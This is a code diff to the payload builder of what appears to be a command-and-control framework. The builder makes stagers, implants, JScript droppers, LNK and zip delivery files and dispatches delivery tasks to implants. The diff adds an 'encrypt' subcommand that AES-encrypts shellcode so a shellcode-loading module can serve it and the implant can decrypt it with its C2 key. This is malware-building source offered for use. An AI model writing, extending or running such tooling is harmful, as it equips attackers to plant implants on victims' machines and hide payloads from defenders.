@@ -18,7 +18,7 @@ try:
         edit_config  as edit_build_cfg,
         DEFAULT_CONFIG as _BUILD_DEFAULTS,
     )
-    from bab.build    import build_all, build_stager, build_implant
+    from bab.build    import build_all, build_stager, build_implant, encrypt_shellcode_file
     from bab.jscript  import do_stager as jscript_stager
     from bab.lnk      import do_lnk
     from bab.zip      import embed_in_zip
@@ -66,9 +66,10 @@ class BuildMixin:
     # ── build ─────────────────────────────────────────────────────────────────
 
     def do_build(self, arg):
-        """build [config|all|stager|implant|jscript|lnk|zip|deliver]  —  Payload builder"""
+        """build [config|all|stager|implant|jscript|lnk|zip|deliver|encrypt]  —  Payload builder"""
         if not self._build_guard(): return
-        sub = arg.strip().split()[0].lower() if arg.strip() else ""
+        parts = arg.strip().split()
+        sub   = parts[0].lower() if parts else ""
         dispatch = {
             "config":  self._do_build_config,
             "all":     self._do_build_all,
@@ -78,6 +79,7 @@ class BuildMixin:
             "lnk":     self._do_build_lnk,
             "zip":     self._do_build_zip,
             "deliver": self._do_build_deliver,
+            "encrypt": lambda: self._do_build_encrypt(parts[1:]),
         }
         if sub in dispatch:
             dispatch[sub]()
@@ -87,7 +89,7 @@ class BuildMixin:
     def _do_build_status(self):
         cfg  = self._build_cfg()
         show_build_cfg(cfg)
-        subs = "config · all · stager · implant · jscript · lnk · zip · deliver"
+        subs = "config · all · stager · implant · jscript · lnk · zip · deliver · encrypt"
         print(f"  {bold('Subcommands:')}  {grey(subs)}\n")
 
     def _do_build_config(self):
@@ -145,8 +147,21 @@ class BuildMixin:
             ok(f"Delivery task dispatched  {cyan(task_id)}")
             info(f"Run  {grey(f'output {task_id}')}  to verify execution")
 
+    def _do_build_encrypt(self, args: list):
+        """Encrypt a shellcode file with AES-256-CBC using the build config key/IV."""
+        if not args:
+            err("Usage: build encrypt <input_file> [output_file]")
+            info("Encrypts a raw shellcode file so it can be served for the shellcode_load module.")
+            info("The implant decrypts using the same key/IV as its C2 comms.")
+            return
+        input_path  = Path(args[0]).expanduser()
+        output_path = Path(args[1]).expanduser() if len(args) > 1 else input_path.with_suffix(".enc")
+        encrypt_shellcode_file(input_path, output_path, self._build_cfg())
+
     def complete_build(self, text, line, begidx, endidx):
-        subs = ["config", "all", "stager", "implant", "jscript", "lnk", "zip", "deliver"]
+        subs = ["config", "all", "stager", "implant", "jscript", "lnk", "zip", "deliver", "encrypt"]
+        if any(s in line for s in ["encrypt"]):
+            return self._path_complete(text, line, begidx)
         return [s for s in subs if s.startswith(text)]
 
     # ── generate ──────────────────────────────────────────────────────────────
